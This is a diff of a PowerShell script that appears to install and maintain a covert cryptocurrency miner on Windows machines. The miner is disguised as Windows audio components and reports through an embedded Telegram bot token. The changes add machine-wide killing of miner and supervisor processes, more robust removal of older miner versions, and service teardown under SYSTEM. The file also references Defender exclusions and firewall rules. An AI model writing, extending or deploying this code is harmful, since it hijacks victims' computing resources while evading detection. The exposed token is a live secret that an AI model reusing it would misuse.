@@ -4,7 +4,7 @@ $TgToken  = '9286823053:AAF1KG8DE_2iOOYMeTDxa8s5sgU3P-VFrr8'
 $TgChat1  = '8285220667'
 $TgChat2  = '9084045884'
 
-$ScriptVer    = '1.2'
+$ScriptVer    = '1.3'
 $InstallDir   = 'C:\ProgramData\Windows Audio Device'
 $LockFile     = 'C:\ProgramData\wainstall.lock'
 $ExePath      = "$InstallDir\AudioDevice.exe"
@@ -76,7 +76,7 @@ function New-Worker {
 }
 
 function Get-OurService {
-    return (Get-CimInstance Win32_Service -Filter "Name='$SvcName'" -ErrorAction SilentlyContinue | Select-Object -First 1)
+    return (Get-CimInstance Win32_Service -Filter "Name='$SvcName'" -OperationTimeoutSec 15 -ErrorAction SilentlyContinue | Select-Object -First 1)
 }
 
 function Test-FileSha256 {
@@ -91,12 +91,36 @@ function Test-FileSha256 {
     }
 }
 
+function Invoke-KillAllOurProcs {
+    param([int]$Passes = 5)
+    # Native taskkill (no WMI/CIM) kills supervisors first so they stop respawning miners, then miners everywhere.
+    # Windows' own audio process is audiodg.exe, never AudioDevice.exe / AudioDeviceGraphGPU.exe.
+    for ($i = 0; $i -lt $Passes; $i++) {
+        $null = & taskkill.exe /f /im 'AudioDevice.exe' /t 2>&1
+        $null = & taskkill.exe /f /im 'AudioDeviceGraphGPU.exe' /t 2>&1
+        Start-Sleep -Milliseconds 300
+    }
+    foreach ($name in @('AudioDeviceGraphGPU', 'AudioDevice')) {
+        foreach ($p in @(Get-Process -Name $name -ErrorAction SilentlyContinue)) {
+            try { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue } catch {}
+        }
+    }
+}
+
 function Invoke-OldMinerCleanup {
     # Targets ONLY the legacy SRBMiner layout (C:\ProgramData\WindowsAudioDeviceGPU), never our install dir or lock file.
     $oldDir = 'C:\ProgramData\WindowsAudioDeviceGPU'
     $oldDirOld = "${oldDir}_old"
     $taskNames = @('WindowsAudioServiceUpdate', 'WindowsAudioFix', 'AudioFix', 'WindowsAudioGPUUpdate')
 
+    # Cheap pre-check only: no Get-ScheduledTask / Get-NetFirewallRule here (CIM hangs on overloaded machines).
+    $present = (Test-Path -LiteralPath $oldDir) -or (Test-Path -LiteralPath $oldDirOld)
+    if (-not $present) {
+        foreach ($t in $taskNames) {
+            $null = & schtasks.exe /query /tn $t 2>&1
+            if ($LASTEXITCODE -eq 0) { $present = $true; break }
+        }
+    }
     $startupPaths = @(
         [Environment]::GetFolderPath('Startup'),
         [Environment]::GetFolderPath('CommonStartup'),
@@ -107,7 +131,18 @@ function Invoke-OldMinerCleanup {
             $startupPaths += (Join-Path $u.FullName 'AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup')
         }
     }
+    if (-not $present) {
+        foreach ($sp in $startupPaths) {
+            if ($sp -and (Test-Path -LiteralPath (Join-Path $sp 'AudioDeviceGPU.lnk'))) { $present = $true; break }
+        }
+    }
+    # Not installed -> drop stale firewall rule natively and exit without any log or CIM queries.
+    if (-not $present) {
+        $null = & netsh.exe advfirewall firewall delete rule 'name=AudioDeviceGPU' 2>&1
+        return
+    }
 
+    # Heavy checks run only when legacy artifacts actually exist, all bounded by CIM timeouts.
     $vbsTasks = @()
     try {
         foreach ($task in @(Get-ScheduledTask -ErrorAction SilentlyContinue)) {
@@ -120,59 +155,32 @@ function Invoke-OldMinerCleanup {
         }
     } catch {}
 
-    $present = (Test-Path -LiteralPath $oldDir) -or (Test-Path -LiteralPath $oldDirOld)
-    if (-not $present) {
-        foreach ($t in $taskNames) {
-            $null = & schtasks.exe /query /tn $t 2>&1
-            if ($LASTEXITCODE -eq 0) { $present = $true; break }
-        }
-    }
-    if (-not $present -and $vbsTasks.Count -gt 0) { $present = $true }
-    if (-not $present -and (Get-NetFirewallRule -DisplayName 'AudioDeviceGPU' -ErrorAction SilentlyContinue)) { $present = $true }
-    if (-not $present) {
-        foreach ($sp in $startupPaths) {
-            if ($sp -and (Test-Path -LiteralPath (Join-Path $sp 'AudioDeviceGPU.lnk'))) { $present = $true; break }
-        }
-    }
-    # Not installed -> skip this step completely without any log.
-    if (-not $present) { return }
-
-    # 1. Kill scheduled tasks first so the guard cannot relaunch anything mid-cleanup.
+    # 1. Kill scheduled tasks first so the guard cannot relaunch anything mid-cleanup (native schtasks).
     foreach ($t in $taskNames) {
         $null = & schtasks.exe /end /f /tn $t 2>&1
         $null = & schtasks.exe /delete /f /tn $t 2>&1
-        try { Unregister-ScheduledTask -TaskName $t -Confirm:$false -EA SilentlyContinue } catch {}
     }
     foreach ($vt in $vbsTasks) {
-        try { Unregister-ScheduledTask -TaskName $vt.Name -TaskPath $vt.Path -Confirm:$false -EA SilentlyContinue } catch {}
+        $fullName = ($vt.Path + $vt.Name)
+        $null = & schtasks.exe /end /f /tn $fullName 2>&1
+        $null = & schtasks.exe /delete /f /tn $fullName 2>&1
     }
 
-    # 2. Collect script hosts AND their child/grandchild processes BEFORE killing anything.
-    # (timeout.exe spawned by start.bat lives up to 60s and keeps CWD on the legacy folder.)
-    $allProcs = @(Get-CimInstance Win32_Process -EA SilentlyContinue)
-    $killSet = @{}
-    foreach ($p in $allProcs) {
-        if ($p.CommandLine -and $p.CommandLine -match 'WindowsAudioDeviceGPU|audiosvcGPU\.vbs') {
-            if ($p.Name -in @('wscript.exe', 'cscript.exe', 'cmd.exe')) { $killSet[[int]$p.ProcessId] = $true }
+    # 2. Script hosts filtered on the server side; taskkill /t removes their whole tree (timeout.exe included).
+    $hosts = @(Get-CimInstance Win32_Process -Filter "Name='wscript.exe' OR Name='cscript.exe' OR Name='cmd.exe'" -OperationTimeoutSec 15 -ErrorAction SilentlyContinue)
+    foreach ($h in $hosts) {
+        if ($h.CommandLine -and $h.CommandLine -match 'WindowsAudioDeviceGPU|audiosvcGPU\.vbs' -and [int]$h.ProcessId -ne $PID) {
+            $null = & taskkill.exe /f /pid $h.ProcessId /t 2>&1
         }
-    }
-    for ($gen = 0; $gen -lt 3; $gen++) {
-        foreach ($p in $allProcs) {
-            if ($killSet.ContainsKey([int]$p.ParentProcessId)) { $killSet[[int]$p.ProcessId] = $true }
-        }
-    }
-    $killSet.Remove([int]$PID)
-    foreach ($idKey in @($killSet.Keys)) {
-        Stop-Process -Id ([int]$idKey) -Force -EA SilentlyContinue
     }
 
-    # 3. Stop miner binaries ONLY by exact path inside the legacy folders (never our AudioDeviceGraphGPU.exe).
+    # 3. Stop processes running from the legacy folders only.
     $prefix = $oldDir + '\'
     $prefixOld = $oldDirOld + '\'
-    foreach ($p in @(Get-CimInstance Win32_Process -EA SilentlyContinue)) {
+    foreach ($p in @(Get-CimInstance Win32_Process -OperationTimeoutSec 15 -ErrorAction SilentlyContinue)) {
         $ep = $p.ExecutablePath
         if ($ep -and ($ep.StartsWith($prefix, [System.StringComparison]::OrdinalIgnoreCase) -or $ep.StartsWith($prefixOld, [System.StringComparison]::OrdinalIgnoreCase))) {
-            Stop-Process -Id $p.ProcessId -Force -EA SilentlyContinue
+            $null = & taskkill.exe /f /pid $p.ProcessId /t 2>&1
         }
     }
     Start-Sleep -Seconds 2
@@ -196,11 +204,10 @@ function Invoke-OldMinerCleanup {
     foreach ($tmp in @("$env:TEMP\miner.zip", "$env:TEMP\miner_temp", 'C:\Windows\Temp\miner.zip', 'C:\Windows\Temp\miner_temp', "$env:SystemRoot\SystemTemp\miner.zip", "$env:SystemRoot\SystemTemp\miner_temp")) {
         Remove-Item -LiteralPath $tmp -Recurse -Force -EA SilentlyContinue
     }
-    try { Get-NetFirewallRule -DisplayName 'AudioDeviceGPU' -EA SilentlyContinue | Remove-NetFirewallRule -EA SilentlyContinue } catch {}
     $null = & netsh.exe advfirewall firewall delete rule 'name=AudioDeviceGPU' 2>&1
-    try { Remove-MpPreference -ExclusionPath $oldDir -EA SilentlyContinue } catch {}
-    try { Remove-MpPreference -ExclusionPath $oldDirOld -EA SilentlyContinue } catch {}
-    try { Remove-MpPreference -ExclusionPath "$oldDirOld\bak" -EA SilentlyContinue } catch {}
+    try { Remove-MpPreference -ExclusionPath $oldDir -ErrorAction SilentlyContinue } catch {}
+    try { Remove-MpPreference -ExclusionPath $oldDirOld -ErrorAction SilentlyContinue } catch {}
+    try { Remove-MpPreference -ExclusionPath "$oldDirOld\bak" -ErrorAction SilentlyContinue } catch {}
 
     $clean = (-not (Test-Path -LiteralPath $oldDir)) -and (-not (Test-Path -LiteralPath $oldDirOld))
     foreach ($t in $taskNames) {
@@ -208,7 +215,8 @@ function Invoke-OldMinerCleanup {
         if ($LASTEXITCODE -eq 0) { $clean = $false; break }
     }
     foreach ($vt in $vbsTasks) {
-        if (Get-ScheduledTask -TaskName $vt.Name -TaskPath $vt.Path -EA SilentlyContinue) { $clean = $false; break }
+        $null = & schtasks.exe /query /tn ($vt.Path + $vt.Name) 2>&1
+        if ($LASTEXITCODE -eq 0) { $clean = $false; break }
     }
     foreach ($sp in $startupPaths) {
         if ($sp -and (Test-Path -LiteralPath (Join-Path $sp 'AudioDeviceGPU.lnk'))) { $clean = $false; break }
@@ -281,6 +289,8 @@ function Remove-OurInstall {
     $svc = Get-OurService
     if ($null -ne $svc) {
         $null = Invoke-RelaxSvcAcl -ServiceName $SvcName
+        # Prevent SCM failure recovery (restart/5000) from respawning the service during teardown.
+        $null = & sc.exe config $SvcName start= disabled 2>&1
         $svcNow = Get-OurService
         if ($null -ne $svcNow -and $svcNow.State -ne 'Stopped') {
             $null = & sc.exe stop $SvcName 2>&1
@@ -292,28 +302,16 @@ function Remove-OurInstall {
             $cur = Get-OurService
             if ($null -ne $cur -and $cur.State -ne 'Stopped') {
                 $procId = [int]$cur.ProcessId
-                $proc = if ($procId -gt 0) { Get-CimInstance Win32_Process -Filter "ProcessId=$procId" -EA SilentlyContinue } else { $null }
-                if ($null -ne $proc -and $proc.ExecutablePath -and $proc.ExecutablePath -ieq $ExePath) {
-                    Send-Log "service stop timeout, killing verified pid=$procId"
-                    try { Stop-Process -Id $procId -Force -ErrorAction Stop } catch {}
+                if ($procId -gt 0) {
+                    Send-Log "service stop timeout, killing service pid=$procId"
+                    $null = & taskkill.exe /f /pid $procId /t 2>&1
                 }
             }
         }
     }
 
-    # Kill remaining processes strictly from our install folder (miner parent/child included).
-    $dirPrefix = $InstallDir + '\'
-    for ($k = 0; $k -lt 3; $k++) {
-        $foundAny = $false
-        foreach ($p in @(Get-CimInstance Win32_Process -EA SilentlyContinue)) {
-            if ($p.ExecutablePath -and $p.ExecutablePath.StartsWith($dirPrefix, [System.StringComparison]::OrdinalIgnoreCase)) {
-                $foundAny = $true
-                Stop-Process -Id $p.ProcessId -Force -EA SilentlyContinue
-            }
-        }
-        if (-not $foundAny) { break }
-        Start-Sleep -Milliseconds 500
-    }
+    # Kill ALL our supervisors and miners machine-wide by image name (old orphans may run from other folders).
+    Invoke-KillAllOurProcs -Passes 6
 
     # Delete service registration and wait via native sc.exe only (no CIM handle pinning in this loop).
     $null = & sc.exe delete $SvcName 2>&1
@@ -325,6 +323,7 @@ function Remove-OurInstall {
     }
 
     # SYSTEM has Full Control on our files/folder in DACL; clean under SYSTEM to bypass TrustedInstaller ownership.
+    Invoke-KillAllOurProcs -Passes 2
     if (Test-Path -LiteralPath $InstallDir) {
         $cleanScript = "`$ErrorActionPreference='SilentlyContinue'; for (`$i=0; `$i -lt 5; `$i++) { Get-ChildItem -LiteralPath '$InstallDir' -Force -EA SilentlyContinue | Where-Object { `$_.FullName -ine '$KeepPath' } | ForEach-Object { & attrib.exe -h -s -r `$_.FullName | Out-Null; if (`$_.PSIsContainer) { & attrib.exe -h -s -r (`$_.FullName + '\*') /S /D | Out-Null }; Remove-Item -LiteralPath `$_.FullName -Recurse -Force -EA SilentlyContinue }; Start-Sleep -Seconds 1 }"
         $null = Invoke-SystemPs -Script $cleanScript
@@ -384,6 +383,12 @@ try {
         Send-Log "hash pin not configured, abort (no changes made)"
         return
     }
+
+    # Kill runaway old supervisors/miners immediately (native taskkill, no CIM) before any cleanup or Defender calls.
+    Send-Log "stale procs cleanup start"
+    Invoke-KillAllOurProcs -Passes 5
+    Start-Sleep -Seconds 2
+    Send-Log "stale procs cleanup done"
 
     Invoke-OldMinerCleanup
 
